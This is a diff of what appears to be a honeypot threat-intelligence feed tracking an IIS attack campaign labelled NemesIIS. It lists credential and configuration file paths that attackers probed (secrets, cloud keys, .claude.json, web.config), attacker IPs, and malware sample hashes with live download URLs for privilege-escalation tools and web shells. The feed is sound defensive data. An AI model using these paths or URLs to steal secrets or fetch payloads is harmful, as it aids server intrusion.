+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.amplifyrc",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.boto",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.claude.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.gitconfig",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.htpasswd",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.mcp.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.s3cfg",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.terraform.lock.hcl",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\App_Code",
@@ -123256,34 +123382,34 @@
     {
       "path": "C:\\inetpub\\wwwroot\\api-key*",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\api_key*",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\apikey*",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\app*.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\aspnet_client",
@@ -123296,10 +123422,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\aws_s3_config.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\bin",
@@ -123344,74 +123470,74 @@
     {
       "path": "C:\\inetpub\\wwwroot\\boto.cfg",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\config*.ini",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\config*.js",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\config*.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\config*.php",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\config*.yaml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\config*.yml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\connect*.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\connect*.php",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\credentials",
@@ -123424,10 +123550,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\credentials.tfrc.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\css",
@@ -123440,26 +123566,26 @@
     {
       "path": "C:\\inetpub\\wwwroot\\db*.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\db*.php",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\dbconex*.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\dn*.aspx",
@@ -123560,10 +123686,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\flowise.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\g*.b64",
@@ -123680,18 +123806,18 @@
     {
       "path": "C:\\inetpub\\wwwroot\\keys.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\keys.txt",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\kt3.html",
@@ -123712,34 +123838,34 @@
     {
       "path": "C:\\inetpub\\wwwroot\\librechat.yaml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\litellm*.yaml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\llm*.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\llm*.yaml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\login.aspx",
@@ -123760,18 +123886,18 @@
     {
       "path": "C:\\inetpub\\wwwroot\\mail*.php",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\mcp.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\media",
@@ -123800,10 +123926,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\openai.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\p10.aspx",
@@ -123840,10 +123966,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\parameters.yml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\ping.txt",
@@ -124032,10 +124158,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\s3.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\s4.txt",
@@ -124056,82 +124182,82 @@
     {
       "path": "C:\\inetpub\\wwwroot\\sam-template.yaml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\secrets*.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\secrets*.txt",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\secrets*.yaml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\secrets*.yml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\security*.php",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\serverless.yaml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\serverless.yml",
       "kind": "web roots (listed)",
-      "times_requested": 4,
+      "times_requested": 6,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\settings*.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\settings*.php",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\shell.aspx",
@@ -124152,10 +124278,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\sites*.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\t.b64",
@@ -124232,10 +124358,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\team-provider-info.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\temp",
@@ -124248,10 +124374,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\template.yaml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\terraform.tfstate",
@@ -125568,18 +125694,18 @@
     {
       "path": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\web.config",
       "kind": "web server configuration",
-      "times_requested": 14,
+      "times_requested": 20,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config",
       "kind": "web server configuration",
-      "times_requested": 14,
+      "times_requested": 20,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\Windows\\System32\\inetsrv\\appcmd.exe",
@@ -125592,10 +125718,10 @@
     {
       "path": "C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config",
       "kind": "web server configuration",
-      "times_requested": 256,
+      "times_requested": 258,
       "distinct_sources": 2,
       "first_seen": "2026-12-14",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\Windows\\Temp,C:\\Windows\\System32\\inetsrv,C:\\Windows\\System32,C:\\inetpub",
@@ -125664,10 +125790,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\web.config",
       "kind": "web server configuration",
-      "times_requested": 58,
+      "times_requested": 66,
       "distinct_sources": 2,
       "first_seen": "2026-12-14",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\web.config*",
@@ -125712,10 +125838,10 @@
     {
       "path": "C:\\web.config",
       "kind": "web server configuration",
-      "times_requested": 3,
+      "times_requested": 5,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-29"
     },
     {
       "path": "C:\\xampp\\htdocs\\web.config",
@@ -126976,7 +127102,7 @@
       "ip": "103.47.145.180",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-29",
-      "requests": 1765,
+      "requests": 1995,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -127748,7 +127874,7 @@
       "ip": "128.14.224.248",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-29",
-      "requests": 16663,
+      "requests": 16779,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -128272,7 +128398,7 @@
       "ip": "146.70.117.62",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-29",
-      "requests": 49122,
+      "requests": 49304,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -128939,7 +129065,7 @@
       "ip": "167.148.88.195",
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-29",
-      "requests": 119744,
+      "requests": 120140,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
@@ -134049,7 +134175,7 @@
       "ip": "45.148.10.125",
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-29",
-      "requests": 754,
+      "requests": 790,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
@@ -136212,7 +136338,7 @@
       "ip": "95.214.181.8",
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-29",
-      "requests": 70781,
+      "requests": 72216,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -136529,6 +136655,13 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "17b666b293cfc8a852199c77440f2ae04c1ff3312abdfdd82edfe859b8e1f8fe",
+      "file_name": "17b666b293cfc8a8.bin",
+      "type": "executable",
+      "size": 754688,
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "ab660ac78c1f3cffc746a027177f0da0807bc21c57556673fa3c097ddd5bea7f",
       "file_name": "18NRjwXfxCENvqosn5AsOTzfA8wN0BfgODP73L59J5jAW87G5hSxS6fmZ3YoiRDM",
       "type": "executable",
@@ -136758,10 +136891,10 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "cfad74a43ace470bac5d17bbed033d5c480fbd5e80f47db59f23fff2604f3d4b",
+      "sha256": "2faf9fcebe514a859d3c5e55523b94349072013c7a79024f492b80503adfe30d",
       "file_name": "2j1b6qd728pxcp8h.ps1",
       "type": "script",
-      "size": 19810,
+      "size": 96393,
       "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
       "delivered_by": "NemesIIS"
     },
@@ -136782,10 +136915,10 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "2faf9fcebe514a859d3c5e55523b94349072013c7a79024f492b80503adfe30d",
+      "sha256": "cfad74a43ace470bac5d17bbed033d5c480fbd5e80f47db59f23fff2604f3d4b",
       "file_name": "2j1b6qd728pxcp8h.ps1",
       "type": "script",
-      "size": 96393,
+      "size": 19810,
       "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
       "delivered_by": "NemesIIS"
     },
@@ -138136,17 +138269,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "30fac8483627e19ffd78dcb7ba656462c8ab7ed2a2e704bde5717c9c575b086f",
-      "file_name": "JuicyPotatoNG.exe",
-      "type": "executable",
-      "size": 183808,
-      "url": "http://194.165.16.21:8091/sfpub/JuicyPotatoNG.exe",
-      "virustotal": "48/70",
-      "sandbox_report": "https://tria.ge/261221-lc6baavy7m",
-      "family": "juicypotato",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "602dbcf4008c585582d5e5d5c8ddb1932fdee07a14308e9cbf937904f31df1f7",
       "file_name": "JuicyPotatoNG.exe",
       "type": "executable",
@@ -138154,6 +138276,17 @@
       "url": "http://121.66.26.51/exploit/JuicyPotatoNG.exe",
       "virustotal": "53/64",
       "sandbox_report": "https://tria.ge/261214-gykt9acx2x",
+      "family": "juicypotato",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "30fac8483627e19ffd78dcb7ba656462c8ab7ed2a2e704bde5717c9c575b086f",
+      "file_name": "JuicyPotatoNG.exe",
+      "type": "executable",
+      "size": 183808,
+      "url": "http://194.165.16.21:8091/sfpub/JuicyPotatoNG.exe",
+      "virustotal": "48/70",
+      "sandbox_report": "https://tria.ge/261221-lc6baavy7m",
       "family": "juicypotato",
       "delivered_by": "NemesIIS"
     },
@@ -138210,27 +138343,23 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "c4b543e2abdea03aea73974ec1cd6cd5c50833a19a666e860952e7d08150ccea",
-      "file_name": "SyncHost.exe",
-      "type": "binary",
-      "size": 606362,
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "8dc3bbd143267f013c8355e8cc2cb15d208056d855d0b65ad59d954795eb31f0",
+      "sha256": "a00f56f59e9cce16cbb2b1693f55286333cfa9e20ff76a41adddc0cfcf32748e",
       "file_name": "SyncHost.exe",
       "type": "executable",
-      "size": 622112,
-      "url": "http://my.robifirex.com/sys/SyncHost.exe",
-      "virustotal": "45/70",
-      "sandbox_report": "https://tria.ge/261228-c443vsfz9s",
+      "size": 523808,
+      "url": "https://nrastar.com/sys/SyncHost.exe",
+      "virustotal": "29/64",
+      "sandbox_report": "https://tria.ge/261217-rkljqsbt3m",
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "e585c7d2570fb157884926d94a7a58f59036e97fe6d0fb71265826d849614d4f",
+      "sha256": "487fb9113d11a7fb17c9c44373ffa338536c4a8a414788525466f8933454bada",
       "file_name": "SyncHost.exe",
-      "type": "binary",
-      "size": 538112,
+      "type": "executable",
+      "size": 587808,
+      "url": "http://ffokikll.cliudbet.com/sys/SyncHost.exe",
+      "virustotal": "46/65",
+      "sandbox_report": "https://tria.ge/261226-w6ka1sh13v",
       "delivered_by": "NemesIIS"
     },
     {
@@ -138244,20 +138373,20 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "213f83ec94daf81df628311041ca5598827ca26fd6ac44423e063983f73089fb",
+      "sha256": "8dc3bbd143267f013c8355e8cc2cb15d208056d855d0b65ad59d954795eb31f0",
       "file_name": "SyncHost.exe",
       "type": "executable",
-      "size": 622862,
+      "size": 622112,
+      "url": "http://my.robifirex.com/sys/SyncHost.exe",
+      "virustotal": "45/70",
+      "sandbox_report": "https://tria.ge/261228-c443vsfz9s",
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "a00f56f59e9cce16cbb2b1693f55286333cfa9e20ff76a41adddc0cfcf32748e",
+      "sha256": "c4b543e2abdea03aea73974ec1cd6cd5c50833a19a666e860952e7d08150ccea",
       "file_name": "SyncHost.exe",
-      "type": "executable",
-      "size": 523808,
-      "url": "https://nrastar.com/sys/SyncHost.exe",
-      "virustotal": "29/64",
-      "sandbox_report": "https://tria.ge/261217-rkljqsbt3m",
+      "type": "binary",
+      "size": 606362,
       "delivered_by": "NemesIIS"
     },
     {
@@ -138268,13 +138397,17 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "487fb9113d11a7fb17c9c44373ffa338536c4a8a414788525466f8933454bada",
+      "sha256": "e585c7d2570fb157884926d94a7a58f59036e97fe6d0fb71265826d849614d4f",
+      "file_name": "SyncHost.exe",
+      "type": "binary",
+      "size": 538112,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "213f83ec94daf81df628311041ca5598827ca26fd6ac44423e063983f73089fb",
       "file_name": "SyncHost.exe",
       "type": "executable",
-      "size": 587808,
-      "url": "http://ffokikll.cliudbet.com/sys/SyncHost.exe",
-      "virustotal": "46/65",
-      "sandbox_report": "https://tria.ge/261226-w6ka1sh13v",
+      "size": 622862,
       "delivered_by": "NemesIIS"
     },
     {
@@ -138582,6 +138715,13 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "b8ac3c264680af079c459482d245bc7e052031f69b4fcb4c5183b9eed42a7887",
+      "file_name": "b8ac3c264680af07.bin",
+      "type": "executable",
+      "size": 582144,
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "b91a95b93b41c5cff7fae489c76abcac8709528ef7c136ac5028c80a9fdd40c1",
       "file_name": "b91a95b93b41c5cf.bin",
       "type": "executable",
@@ -138715,6 +138855,16 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "2039e37c0f06591c67496482050983c19ca62b7004c17df45b7bb0e87825532f",
+      "file_name": "c2.ashx",
+      "type": "script",
+      "size": 312541,
+      "virustotal": "9/60",
+      "sandbox_report": "https://tria.ge/261216-ft8j3sec75",
+      "family": "godpotato",
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "4b9d1eb44a3f35121f29b0c16f7a8e9bf93432227b4d731d85cd0b68789aba99",
       "file_name": "c2.ashx",
       "type": "script",
@@ -138725,40 +138875,12 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "a52f9aa7cc1e2dc289a04ccca8101614f4eaab279887c1d0fc8bfd078215103b",
+      "sha256": "61e8398f7f317051f25c708d1534a995d5432f1474d66a6d6e31fac07aeb32db",
       "file_name": "c2.ashx",
-      "type": "executable",
-      "size": 25996800,
-      "virustotal": "1/69",
-      "sandbox_report": "https://tria.ge/261216-f2rxasst7k",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "0f56c703e9b7ddeb90646927bac05a5c6d95308c8e13b88e5d4f4b572423e036",
-      "file_name": "c2.ashx",
-      "type": "executable",
-      "size": 347648,
-      "virustotal": "57/69",
-      "sandbox_report": "https://tria.ge/261215-a8khxaew2p",
-      "family": "juicypotato",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "8524fbc0d73e711e69d60c64f1f1b7bef35c986705880643dd4d5e17779e586d",
-      "file_name": "c2.ashx",
-      "type": "executable",
-      "size": 27136,
-      "virustotal": "43/52",
-      "sandbox_report": "https://tria.ge/261216-psttzagw8q",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "9a8e9d587b570d4074f1c8317b163aa8d0c566efd88f294d9d85bc7776352a28",
-      "file_name": "c2.ashx",
-      "type": "executable",
-      "size": 57344,
-      "virustotal": "63/70",
-      "sandbox_report": "https://tria.ge/261216-pn2c9ahc87",
+      "type": "script",
+      "size": 313174,
+      "virustotal": "9/61",
+      "sandbox_report": "https://tria.ge/261216-ft93xaec76",
       "family": "godpotato",
       "delivered_by": "NemesIIS"
     },
@@ -138773,6 +138895,25 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "8524fbc0d73e711e69d60c64f1f1b7bef35c986705880643dd4d5e17779e586d",
+      "file_name": "c2.ashx",
+      "type": "executable",
+      "size": 27136,
+      "virustotal": "43/52",
+      "sandbox_report": "https://tria.ge/261216-psttzagw8q",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "0f56c703e9b7ddeb90646927bac05a5c6d95308c8e13b88e5d4f4b572423e036",
+      "file_name": "c2.ashx",
+      "type": "executable",
+      "size": 347648,
+      "virustotal": "57/69",
+      "sandbox_report": "https://tria.ge/261215-a8khxaew2p",
+      "family": "juicypotato",
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "4a9a55ad0ab9e5332fda9a28f118039b7379a778408b69d57281d2f08ccdab6a",
       "file_name": "c2.ashx",
       "type": "script",
@@ -138782,22 +138923,21 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "2039e37c0f06591c67496482050983c19ca62b7004c17df45b7bb0e87825532f",
+      "sha256": "a52f9aa7cc1e2dc289a04ccca8101614f4eaab279887c1d0fc8bfd078215103b",
       "file_name": "c2.ashx",
-      "type": "script",
-      "size": 312541,
-      "virustotal": "9/60",
-      "sandbox_report": "https://tria.ge/261216-ft8j3sec75",
-      "family": "godpotato",
+      "type": "executable",
+      "size": 25996800,
+      "virustotal": "1/69",
+      "sandbox_report": "https://tria.ge/261216-f2rxasst7k",
       "delivered_by": "NemesIIS"
     },
     {
